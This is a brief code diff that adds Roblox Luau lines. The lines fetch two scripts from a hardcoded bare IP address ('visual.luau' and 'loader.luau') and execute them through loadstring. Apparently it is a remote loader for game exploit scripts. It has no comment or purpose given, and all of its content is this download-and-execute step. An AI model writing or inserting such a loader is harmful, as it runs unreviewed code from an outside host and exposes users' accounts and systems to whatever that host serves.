@@ -1,0 +1,4 @@
+ID="90af1751-54cd-4a23-83df-8a9a33c5750b";
+RUN_AFTER=loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/visual.luau"));
+
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
